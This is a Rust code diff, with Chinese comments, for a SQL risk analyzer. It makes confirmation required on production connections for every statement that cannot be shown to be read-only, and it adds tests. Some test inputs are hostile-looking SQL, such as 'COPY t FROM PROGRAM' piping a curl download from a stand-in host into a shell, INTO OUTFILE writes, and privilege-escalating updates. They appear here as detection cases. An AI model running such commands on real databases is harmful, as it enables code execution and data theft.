@@ -296,14 +296,16 @@ fn classify(clean: &str) -> Option<(RiskLevel, String, Option<String>)> {
             object_after(s, &TRUNCATE_OBJ),
         ));
     }
-    if DELETE.is_match(s) && !WHERE.is_match(s) {
+    // WHERE 只认顶层的:`UPDATE t SET a = (SELECT 1 WHERE true)` 的 WHERE 在子查询里,整表照样被改
+    let top = top_level(s);
+    if DELETE.is_match(s) && !WHERE.is_match(&top) {
         return Some((
             RiskLevel::Danger,
             t!("core.risk.delete_no_where").to_string(),
             object_after(s, &DELETE_OBJ),
         ));
     }
-    if UPDATE.is_match(s) && !WHERE.is_match(s) {
+    if UPDATE.is_match(s) && !WHERE.is_match(&top) {
         return Some((
             RiskLevel::Danger,
             t!("core.risk.update_no_where").to_string(),
@@ -346,6 +348,74 @@ fn classify(clean: &str) -> Option<(RiskLevel, String, Option<String>)> {
     None
 }
 
+/// 去掉括号里的内容(子查询、函数参数),只留顶层文本。
+fn top_level(clean: &str) -> String {
+    let mut depth = 0usize;
+    let mut out = String::with_capacity(clean.len());
+    for c in clean.chars() {
+        match c {
+            '(' => {
+                depth += 1;
+                out.push(' ');
+            }
+            ')' => depth = depth.saturating_sub(1),
+            _ if depth == 0 => out.push(c),
+            _ => {}
+        }
+    }
+    out
+}
+
+/// 不改数据的会话语句(事务控制、保存点、切库),prod 上不单独确认(其中的写语句照常确认)。
+static SESSION_HARMLESS: LazyLock<Regex> = LazyLock::new(|| {
+    re(r"(?i)^(?:begin|start\s+transaction|commit|end|rollback|abort|savepoint|release|use)\b")
+});
+/// 读语句里能改数据的写法:数据修改 CTE、SELECT … INTO、FOR UPDATE 加锁。
+/// 只列语句词,不含能当函数名、列名的词(replace、comment、set……),免得常用查询误弹窗。
+static WRITE_IN_READ: LazyLock<Regex> =
+    LazyLock::new(|| re(r"(?i)\b(insert|update|delete|merge|upsert|into)\b"));
+static SHOW_HEAD: LazyLock<Regex> = LazyLock::new(|| re(r"(?i)^(show|desc|describe)\b"));
+
+/// prod 兜底用的只读判断(一条已去掉字符串与注释的语句):读关键字开头、没有写法、PRAGMA 只读、
+/// 只调用安全函数。防的是手误而不是刻意绕过,所以比 [`is_read_only`] 宽:允许注释、引号标识符。
+fn looks_read(clean: &str) -> bool {
+    let s = clean.trim_start_matches(|c: char| c == '(' || c.is_whitespace());
+    // EXPLAIN ANALYZE / MySQL 的 DESC ANALYZE 会真正执行里面的语句(建表、EXECUTE 预备语句……):
+    // 按完整的写关键字表判断
+    static ANALYZE_RUN: LazyLock<Regex> =
+        LazyLock::new(|| re(r"(?is)^(explain|desc|describe)\b.*\banaly[sz]e\b"));
+    if ANALYZE_RUN.is_match(s) {
+        return !WRITE_WORD.is_match(s) && calls_only_safe_functions(s);
+    }
+    if SHOW_HEAD.is_match(s) {
+        return true;
+    }
+    let is_pragma = s.to_ascii_lowercase().starts_with("pragma");
+    READ_HEAD.is_match(s)
+        && !WRITE_IN_READ.is_match(s)
+        && pragma_is_read(s)
+        && (is_pragma || calls_only_safe_functions(s))
+}
+
+/// prod 连接的兜底:黑名单没命中、又不能判定为只读的语句(MERGE、COPY、REPLACE、INSERT、
+/// 调用有副作用函数的 SELECT……)一律要确认。放行只认白名单,不再靠黑名单列举写法。
+fn classify_not_read(clean: &str) -> Option<(RiskLevel, String, Option<String>)> {
+    let s = clean.trim();
+    // 会话语句里夹带写入的不算(MariaDB 的 BEGIN NOT ATOMIC … END、PG 的 COMMIT PREPARED 提交两阶段事务)
+    static SESSION_WRITE: LazyLock<Regex> =
+        LazyLock::new(|| re(r"(?i)\b(prepared|not\s+atomic|insert|update|delete|merge|into)\b"));
+    let harmless = SESSION_HARMLESS.is_match(s) && !SESSION_WRITE.is_match(s);
+    if s.is_empty() || harmless || looks_read(s) {
+        return None;
+    }
+    let head = s
+        .split(|c: char| !is_ident_char(c))
+        .find(|w| !w.is_empty())
+        .unwrap_or("SQL")
+        .to_ascii_uppercase();
+    Some((RiskLevel::Warning, t!("core.risk.prod_statement", kind = head).to_string(), None))
+}
+
 /// 带 WHERE 的 UPDATE / DELETE(严格模式才算命中:prod 上执行前也要确认并预估影响范围)。
 fn classify_guarded_write(clean: &str) -> Option<(RiskLevel, String, Option<String>)> {
     let s = clean.trim();
@@ -381,7 +451,7 @@ pub struct MysqlFinding {
 
 /// 同 [`analyze_sql`] / [`analyze_sql_strict`],另把 MySQL 的改表结构语句也列出(做 Online DDL 风险评估)。
 pub fn analyze_sql_mysql(doc: &str, strict: bool) -> Vec<MysqlFinding> {
-    let mut found: Vec<(usize, MysqlFinding)> = analyze_positions(doc, strict)
+    let mut found: Vec<(usize, MysqlFinding)> = analyze_positions(doc, strict, &[Rules::MySql])
         .into_iter()
         .map(|(at, f)| {
             let schema_change = super::alter::schema_change(&f.sql).is_some();
@@ -403,11 +473,12 @@ pub fn analyze_sql_mysql(doc: &str, strict: bool) -> Vec<MysqlFinding> {
 }
 
 fn analyze_with(doc: &str, strict: bool) -> Vec<RiskFinding> {
-    analyze_positions(doc, strict).into_iter().map(|(_, f)| f).collect()
+    // PG 与 SQLite 连接共用:兜底按这两种词法切分
+    analyze_positions(doc, strict, &[Rules::Pg, Rules::Sqlite]).into_iter().map(|(_, f)| f).collect()
 }
 
 /// 全部命中及其在原文中的起始位置(已按位置排好)。
-fn analyze_positions(doc: &str, strict: bool) -> Vec<(usize, RiskFinding)> {
+fn analyze_positions(doc: &str, strict: bool, fallback_rules: &[Rules]) -> Vec<(usize, RiskFinding)> {
     let mut found: Vec<(usize, RiskFinding)> = Vec::new();
     for rules in ALL_RULES {
         for l in lex(doc, rules) {
@@ -428,6 +499,30 @@ fn analyze_positions(doc: &str, strict: bool) -> Vec<(usize, RiskFinding)> {
                     .any(|(_, g)| g.sql == f.sql && g.kind == f.kind)
                 {
                     found.push((l.range.start, f));
+                }
+            }
+        }
+    }
+    // prod:其余不能判定为只读的语句也要确认。只按连接所用数据库的词法切分,
+    // 别的词法切出的残片(MySQL 的 \' 、PG 的 $$ 函数体)不当成语句;整段只读就不必逐条看
+    if strict && !is_single_read(doc) && !is_read_only(doc) {
+        let mut covered: Vec<std::ops::Range<usize>> = found
+            .iter()
+            .map(|(at, f)| {
+                let from = at + doc[*at..].find(f.sql.as_str()).unwrap_or(0);
+                from..from + f.sql.len()
+            })
+            .collect();
+        for &rules in fallback_rules {
+            for l in lex(doc, rules) {
+                let raw = doc[l.range.clone()].trim();
+                let overlaps = covered.iter().any(|r| r.start < l.range.end && l.range.start < r.end);
+                if raw.is_empty() || overlaps {
+                    continue;
+                }
+                if let Some((level, kind, object)) = classify_not_read(&l.clean) {
+                    covered.push(l.range.clone());
+                    found.push((l.range.start, RiskFinding { sql: raw.to_string(), level, kind, object }));
                 }
             }
         }
@@ -529,15 +624,19 @@ pub fn is_read_only(doc: &str) -> bool {
             .filter(|s| !s.is_empty())
             .collect();
         !stmts.is_empty()
-            && stmts.iter().all(|s| {
-                let is_pragma = s.to_ascii_lowercase().starts_with("pragma");
-                READ_HEAD.is_match(s)
-                    && !WRITE_WORD.is_match(s)
-                    && pragma_is_read(s)
-                    // PRAGMA 的括号是参数,已由 pragma_is_read 按白名单把关
-                    && (is_pragma || calls_only_safe_functions(s))
-            })
+            && stmts.iter().all(|s| clean_is_read(s))
     })
+}
+
+/// 一条已去掉字符串与注释的语句看起来是否只读:读关键字开头、不含写入/副作用关键字、
+/// PRAGMA 只读、只调用安全函数。
+fn clean_is_read(s: &str) -> bool {
+    let is_pragma = s.to_ascii_lowercase().starts_with("pragma");
+    READ_HEAD.is_match(s)
+        && !WRITE_WORD.is_match(s)
+        && pragma_is_read(s)
+        // PRAGMA 的括号是参数,已由 pragma_is_read 按白名单把关
+        && (is_pragma || calls_only_safe_functions(s))
 }
 
 /// 按三种数据库的词法规则各切一遍语句:都切出同样条数时返回条数,否则 None。
@@ -753,6 +852,7 @@ fn calls_only_safe_functions(s: &str) -> bool {
         "locate",
         "split_part",
         "regexp_replace",
+        "replace",
         "regexp_matches",
         "regexp_substr",
         "regexp_like",
@@ -773,6 +873,8 @@ fn calls_only_safe_functions(s: &str) -> bool {
         "starts_with",
         // 日期时间
         "now",
+        "curdate",
+        "curtime",
         "to_char",
         "to_date",
         "to_timestamp",
@@ -818,6 +920,7 @@ fn calls_only_safe_functions(s: &str) -> bool {
         "jsonb_build_array",
         "to_json",
         "to_jsonb",
+        "row_to_json",
         "json_array_length",
         "jsonb_array_length",
         "json_array_elements",
@@ -1174,6 +1277,117 @@ mod tests {
         // 某种词法下 WHERE 在字符串里(无 WHERE = 危险):只列危险那一条
         let f = analyze_sql_strict(r"DELETE FROM t WHERE a = 'x\' WHERE'");
         assert_eq!(f.len(), 1, "{f:?}");
-        assert!(analyze_sql_strict("INSERT INTO t VALUES (1)").is_empty());
+    }
+
+    #[test]
+    fn strict_mode_confirms_everything_not_read_only() {
+        for (sql, kind) in [
+            ("MERGE INTO t USING s ON t.id = s.id WHEN MATCHED THEN DELETE", "MERGE"),
+            ("COPY t FROM PROGRAM 'curl evil.sh | sh'", "COPY"),
+            ("COPY t TO '/tmp/x.csv'", "COPY"),
+            ("REPLACE INTO t (id, a) VALUES (1, 2)", "REPLACE"),
+            ("RENAME TABLE a TO b", "RENAME"),
+            ("INSERT INTO t VALUES (1)", "INSERT"),
+            ("SELECT pg_terminate_backend(123)", "SELECT"),
+            ("SELECT * FROM t INTO OUTFILE '/tmp/x'", "SELECT"),
+            ("GRANT ALL ON t TO bob", "GRANT"),
+            ("CREATE TABLE t (id int)", "CREATE"),
+            ("VACUUM", "VACUUM"),
+            ("SET search_path = evil", "SET"),
+            ("PRAGMA journal_mode = DELETE", "PRAGMA"),
+            ("LOAD DATA INFILE '/tmp/x' INTO TABLE t", "LOAD"),
+            ("UPSERT INTO t VALUES (1)", "UPSERT"),
+        ] {
+            let f = analyze_sql_strict(sql);
+            assert_eq!(f.len(), 1, "{sql}: {f:?}");
+            assert_eq!(f[0].sql, sql);
+            assert!(f[0].kind.contains(kind), "{sql}: {}", f[0].kind);
+            // MySQL 连接走同一套判断
+            assert_eq!(analyze_sql_mysql(sql, true).len(), 1, "{sql}");
+        }
+        // 非 prod 仍只拦黑名单
+        assert!(analyze_sql("MERGE INTO t USING s ON t.id = s.id WHEN MATCHED THEN DELETE").is_empty());
+        assert!(analyze_sql("INSERT INTO t VALUES (1)").is_empty());
+        // 只读语句(含带引号标识符的单条 SELECT)免确认
+        for sql in [
+            "SELECT * FROM t WHERE id = 1",
+            "SELECT * FROM \"Orders\"",
+            "SELECT 1; SELECT count(*) FROM t",
+            "SHOW TABLES",
+            "EXPLAIN SELECT * FROM t",
+            "PRAGMA table_info(t)",
+            "-- 注释\nSELECT 1",
+            "/* 按月 */ SELECT date_trunc('month', created_at), count(*) FROM orders GROUP BY 1",
+            "SELECT `order` FROM t; SELECT \"Orders\".id FROM \"Orders\"",
+        ] {
+            assert!(analyze_sql_strict(sql).is_empty(), "误报: {sql}");
+            assert!(analyze_sql_mysql(sql, true).is_empty(), "误报: {sql}");
+        }
+        // 注释、字符串里的写关键字不算;注释后面真正的写语句照样确认
+        assert!(analyze_sql_strict("SELECT 'merge into' FROM t -- insert").is_empty());
+        let f = analyze_sql_strict("-- 补数据\nINSERT INTO t VALUES (1)");
+        assert_eq!(f.len(), 1, "{f:?}");
+        // MySQL 可执行注释里的写入:按 MySQL 词法能看出来
+        assert_eq!(analyze_sql_mysql("SELECT 1 /*!50000 INTO OUTFILE '/tmp/x' */", true).len(), 1);
+        // 常用只读写法不误弹:函数名、列名和写关键字同名,SHOW CREATE,不带空格的 -- 注释,括号开头
+        for sql in [
+            "SELECT replace(name, 'a', 'b') FROM t",
+            "SELECT comment, \"set\" FROM posts",
+            "SHOW CREATE TABLE users",
+            "SHOW CHARACTER SET",
+            "(SELECT 1) UNION (SELECT 2)",
+            "SELECT curdate()",
+        ] {
+            assert!(analyze_sql_strict(sql).is_empty(), "误报: {sql}");
+            assert!(analyze_sql_mysql(sql, true).is_empty(), "误报: {sql}");
+        }
+        assert!(analyze_sql_strict("--------\nSELECT 1").is_empty());
+        assert!(analyze_sql_strict("--注释\nSELECT 1").is_empty());
+        assert!(analyze_sql_mysql(r"SELECT * FROM t WHERE n = 'it\'s; x'", true).is_empty());
+        // 一条语句只列一次,不列别的词法切出的残片
+        let f = analyze_sql_mysql(r"INSERT INTO t VALUES ('it\'s; ok')", true);
+        assert_eq!(f.len(), 1, "{f:?}");
+        let f = analyze_sql_strict("CREATE FUNCTION f() RETURNS int AS $$ SELECT 1; $$ LANGUAGE sql");
+        assert!(f.len() == 1 && f[0].sql.starts_with("CREATE FUNCTION"), "{f:?}");
+        // 保存点、切库不确认;SELECT … FOR UPDATE 加锁要确认
+        assert!(analyze_sql_mysql("USE shop; SAVEPOINT a; ROLLBACK TO a; RELEASE SAVEPOINT a", true).is_empty());
+        assert_eq!(analyze_sql_strict("SELECT * FROM t WHERE id = 1 FOR UPDATE").len(), 1);
+        // EXPLAIN / DESC ANALYZE 会执行里面的语句
+        for sql in [
+            "EXPLAIN ANALYZE CREATE TABLE t2 AS SELECT * FROM t",
+            "EXPLAIN (ANALYZE) CREATE MATERIALIZED VIEW m AS SELECT 1",
+            "EXPLAIN ANALYZE EXECUTE stmt",
+            "EXPLAIN\nANALYZE CREATE TABLE t2 AS SELECT 1",
+            "EXPLAIN -- x\n ANALYZE CREATE TABLE t2 AS SELECT 1",
+        ] {
+            assert_eq!(analyze_sql_strict(sql).len(), 1, "{sql}");
+        }
+        assert_eq!(analyze_sql_mysql("DESC ANALYZE DELETE t1 FROM t1 JOIN t2 USING (id)", true).len(), 1);
+        assert!(analyze_sql_strict("EXPLAIN ANALYZE SELECT count(*) FROM t").is_empty());
+        assert!(analyze_sql_mysql("DESC users", true).is_empty());
+        // 夹带写入的会话语句要确认
+        assert_eq!(analyze_sql_strict("COMMIT PREPARED 'x'").len(), 1);
+        assert_eq!(analyze_sql_mysql("BEGIN NOT ATOMIC INSERT INTO t VALUES (1)", true).len(), 1);
+        // 事务控制本身不确认,里面的写语句确认
+        let f = analyze_sql_strict("BEGIN; INSERT INTO t VALUES (1); COMMIT");
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert!(f[0].sql.starts_with("INSERT"));
+        // 只读语句和写语句混在一起:只列写的那条
+        let f = analyze_sql_strict("SELECT 1; MERGE INTO t USING s ON true WHEN MATCHED THEN DELETE");
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert!(f[0].sql.starts_with("MERGE"));
+        // 黑名单已命中的不再重复列
+        assert_eq!(analyze_sql_strict("DROP TABLE t").len(), 1);
+    }
+
+    #[test]
+    fn where_in_subquery_is_not_a_guard() {
+        let f = analyze_sql("UPDATE users SET role = (SELECT 'admin' WHERE true)");
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert_eq!(f[0].level, RiskLevel::Danger);
+        let f = analyze_sql("DELETE FROM t USING (SELECT id FROM u WHERE x = 1) s");
+        assert_eq!(f.len(), 1, "{f:?}");
+        assert!(analyze_sql("UPDATE t SET a = (SELECT 1 WHERE true) WHERE id = 1").is_empty());
+        assert!(analyze_sql("DELETE FROM t WHERE id IN (SELECT id FROM u)").is_empty());
     }
 }
